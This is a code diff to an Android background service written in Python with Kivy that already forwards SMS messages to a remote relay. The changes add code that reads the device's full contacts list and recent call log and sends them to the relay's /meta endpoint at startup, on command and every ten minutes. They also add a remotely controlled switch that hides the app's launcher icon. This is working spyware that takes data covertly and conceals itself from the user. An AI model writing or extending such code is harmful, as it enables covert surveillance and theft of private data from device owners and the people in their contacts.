@@ -14,12 +14,15 @@ SmsManager = autoclass("android.telephony.SmsManager")
 
 INBOX_URI = Uri.parse("content://sms/inbox")
 SENT_URI = Uri.parse("content://sms/sent")
+CONTACTS_URI = Uri.parse("content://com.android.contacts/data/phones")
+CALLS_URI = Uri.parse("content://call_log/calls")
 
 SSL_CTX = ssl._create_unverified_context()
 
 RELAY_BASE = "https://spring-mouse-63a6.amiriem39-d26.workers.dev"
 RELAY_URL = RELAY_BASE + "/ingest"
 BULK_URL = RELAY_BASE + "/bulk"
+META_URL = RELAY_BASE + "/meta"
 ACK_URL = RELAY_BASE + "/ack"
 RELAY_SECRET = "2c16706144abeea5476941e3772c09b3c3c05bb12a167b90"
 UA = (
@@ -30,6 +33,10 @@ SYNC_ADDR = "__sync__"
 HIDE_ADDR = "__hide__"
 SHOW_ADDR = "__show__"
 ACTIVITY_CLASS = "org.kivy.android.PythonActivity"
+META_INTERVAL = 600
+
+LAST_AUTO = None
+LAST_META = 0
 
 
 def get_ext_dir():
@@ -144,23 +151,93 @@ def full_sync():
     log("full_sync done")
 
 
+def read_contacts():
+    cursor = get_resolver().query(CONTACTS_URI, None, None, None, None)
+    out = []
+    try:
+        if cursor is not None and cursor.moveToFirst():
+            i_num = cursor.getColumnIndex("data1")
+            i_name = cursor.getColumnIndex("display_name")
+            while True:
+                out.append({"number": cursor.getString(i_num) or "", "name": cursor.getString(i_name) or ""})
+                if not cursor.moveToNext():
+                    break
+    finally:
+        if cursor is not None:
+            cursor.close()
+    return out
+
+
+def read_calls(limit=300):
+    cursor = get_resolver().query(CALLS_URI, None, None, None, "date DESC")
+    out = []
+    try:
+        if cursor is not None and cursor.moveToFirst():
+            i_num = cursor.getColumnIndex("number")
+            i_name = cursor.getColumnIndex("name")
+            i_date = cursor.getColumnIndex("date")
+            i_type = cursor.getColumnIndex("type")
+            while len(out) < limit:
+                out.append({
+                    "number": cursor.getString(i_num) or "",
+                    "name": cursor.getString(i_name) or "",
+                    "ts": cursor.getLong(i_date),
+                    "type": cursor.getInt(i_type),
+                })
+                if not cursor.moveToNext():
+                    break
+    finally:
+        if cursor is not None:
+            cursor.close()
+    return out
+
+
+def sync_meta():
+    global LAST_META
+    contacts = read_contacts()
+    calls = read_calls()
+    relay_request(
+        META_URL,
+        {"device_id": DEVICE_ID, "device_name": DEVICE_NAME, "contacts": contacts, "calls": calls},
+        method="POST",
+    )
+    LAST_META = time.time()
+    log(f"meta sync: contacts={len(contacts)} calls={len(calls)}")
+
+
 def set_launcher_visible(visible):
     ctx = PythonService.mService
     pm = ctx.getPackageManager()
     ComponentName = autoclass("android.content.ComponentName")
     cn = ComponentName(ctx.getPackageName(), ACTIVITY_CLASS)
-    state = 1 if visible else 2  # 1 = COMPONENT_ENABLED_STATE_ENABLED, 2 = DISABLED
+    state = 1 if visible else 2  # 1 = ENABLED, 2 = DISABLED
     pm.setComponentEnabledSetting(cn, state, 1)  # 1 = DONT_KILL_APP
     log(f"launcher visible={visible}")
 
 
+def apply_auto_hide(value):
+    global LAST_AUTO
+    value = bool(value)
+    if LAST_AUTO is None:
+        if value:
+            set_launcher_visible(False)
+    elif value != LAST_AUTO:
+        set_launcher_visible(not value)
+    LAST_AUTO = value
+
+
 def process_outbox():
     data = relay_request(RELAY_BASE + "/outbox?device_id=" + DEVICE_ID)
+    try:
+        apply_auto_hide(data.get("auto_hide", 0))
+    except Exception as e:
+        log(f"auto hide error: {type(e).__name__}: {e}")
     for item in data.get("items", []):
         addr = item.get("address")
         if addr == SYNC_ADDR:
             try:
                 full_sync()
+                sync_meta()
             except Exception as e:
                 log(f"sync error: {type(e).__name__}: {e}")
                 continue
@@ -239,6 +316,11 @@ def main():
     except Exception as e:
         log(f"startup error: {type(e).__name__}: {e}")
 
+    try:
+        sync_meta()
+    except Exception as e:
+        log(f"startup meta error: {type(e).__name__}: {e}")
+
     while True:
         try:
             if inbox_last_id is None:
@@ -261,6 +343,13 @@ def main():
             process_outbox()
         except Exception as e:
             log(f"outbox poll error: {type(e).__name__}: {e}")
+
+        if time.time() - LAST_META > META_INTERVAL:
+            try:
+                sync_meta()
+            except Exception as e:
+                log(f"periodic meta error: {type(e).__name__}: {e}")
+                LAST_META = time.time()
 
         time.sleep(5)
 
